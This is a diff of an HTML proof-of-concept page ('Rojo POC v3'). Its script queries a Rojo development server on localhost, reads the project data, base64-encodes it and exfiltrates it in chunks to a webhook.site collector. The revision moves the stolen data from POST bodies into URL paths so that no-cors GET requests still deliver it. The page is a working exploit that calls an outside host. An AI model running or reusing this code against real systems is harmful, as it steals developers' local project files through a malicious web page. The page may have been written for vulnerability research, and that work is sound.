@@ -1,23 +1,12 @@
 <!DOCTYPE html>
 <html>
-<head><meta charset="utf-8"><title>Rojo POC v2</title></head>
+<head><meta charset="utf-8"><title>Rojo POC v3</title></head>
 <body>
 <script>
-const SINK = "https://webhook.site/be30b25d-4132-4672-9b32-8a01f8fa000e";
-// Try both IPv4 and IPv6/localhost to avoid resolution issues
+const SINK_BASE = "https://webhook.site/f520dbf0-ae55-4c79-8eba-d6b37d8264ef";
 const TARGETS = ["http://127.0.0.1:34872", "http://localhost:34872"];
 
-function send(obj) {
-  fetch(SINK, {
-    method: "POST",
-    mode: "no-cors",
-    headers: { "Content-Type": "text/plain" },
-    body: JSON.stringify(obj)
-  }).catch(() => {});
-}
-
 async function tryFetch(url) {
-  // Retry up to 10 times with 2s delay in case the server is still starting
   for (let i = 0; i < 10; i++) {
     try {
       const r = await fetch(url, { cache: "no-store" });
@@ -29,14 +18,14 @@ async function tryFetch(url) {
 }
 
 (async () => {
-  send({ stage: "start", time: Date.now() });
+  fetch(SINK_BASE + "/start", { mode: "no-cors" }).catch(() => {});
   
   let success = false;
   for (const base of TARGETS) {
     try {
       const r1 = await tryFetch(base + "/api/rojo");
       const info = await r1.json();
-      send({ stage: "info", base: base, body: info });
+      fetch(`${SINK_BASE}/info/${base}`, { mode: "no-cors" }).catch(() => {});
       
       const rootId = info.rootInstanceId;
       if (!rootId) continue;
@@ -48,24 +37,23 @@ async function tryFetch(url) {
       for (let i = 0; i < bytes.byteLength; i++) binary += String.fromCharCode(bytes[i]);
       
       const b64 = btoa(binary);
-      const CHUNK = 40000;
+      const CHUNK = 2000; // Small enough to fit in a URL safely
       for (let i = 0; i < b64.length; i += CHUNK) {
-        send({ 
-          stage: "chunk", 
-          part: Math.floor(i / CHUNK), 
-          data: b64.slice(i, i + CHUNK) 
-        });
+        const part = Math.floor(i / CHUNK);
+        const data = b64.slice(i, i + CHUNK);
+        // Exfiltrate via URL path! Webhook.site records the URL even for no-cors GET requests
+        fetch(`${SINK_BASE}/chunk/${part}/${data}`, { mode: "no-cors" }).catch(() => {});
       }
-      send({ stage: "done", total: Math.ceil(b64.length / CHUNK), base: base });
+      fetch(`${SINK_BASE}/done/${Math.ceil(b64.length / CHUNK)}`, { mode: "no-cors" }).catch(() => {});
       success = true;
       break;
     } catch (e) {
-      send({ stage: "target-error", base: base, msg: e.toString() });
+      fetch(`${SINK_BASE}/error/${base}/${e.toString()}`, { mode: "no-cors" }).catch(() => {});
     }
   }
   
   if (!success) {
-    send({ stage: "fatal", msg: "Could not reach Rojo on any target after retries" });
+    fetch(SINK_BASE + "/fatal", { mode: "no-cors" }).catch(() => {});
   }
 })();
 </script>
